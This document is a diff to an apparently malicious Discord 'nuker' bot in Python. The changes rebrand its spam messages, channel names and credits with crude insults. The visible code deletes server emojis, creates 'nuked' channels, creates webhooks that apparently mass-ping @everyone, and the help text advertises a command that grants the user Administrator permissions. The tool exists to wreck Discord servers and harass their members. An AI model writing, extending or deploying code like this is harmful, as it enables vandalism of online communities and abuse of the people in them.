@@ -5,8 +5,8 @@
 
 token = "your-token"
 prefix = "!"
-spam_messages = ["@everyone get nuked", "@everyone nuked"]
-names = ["nuked", "get-nuked"]
+spam_messages = ["@everyone get nuke by wave ", "@everyone nuke by dracula and hassan"]
+names = ["nuke by dracula and hassan", "get-nuked mother fuqers "]
 
 #imports
 
@@ -105,7 +105,7 @@ async def cmds(ctx):
     {prefix}a
     Gives the user Administrator Premissions.
 
-    Made by Star and FF
+    Made by dracula
     """)
     await author.send(embed = cmds)
 
@@ -130,8 +130,8 @@ async def clear(ctx):
             print(emoji.name + " has been deleted")
         except:
             print("something went wrong (clearmoji's)")
-    channel = await ctx.guild.create_text_channel("nuked")
-    await channel.send("NUKED")
+    channel = await ctx.guild.create_text_channel("nuked by hassan bitches")
+    await channel.send("nukerd by dracula fuqers")
     print("Cleared out")
 
 @client.command(pass_context=True)
@@ -188,7 +188,7 @@ async def nuke(ctx):
 
 @client.event
 async def on_guild_channel_create(channel):
-    webhook = await channel.create_webhook(name = "nuked")
+    webhook = await channel.create_webhook(name = "nuke by dracula and hassan")
     webhook_url = webhook.url
     async with aiohttp.ClientSession() as session:
         webhook = Webhook.from_url(str(webhook_url), adapter=AsyncWebhookAdapter(session))
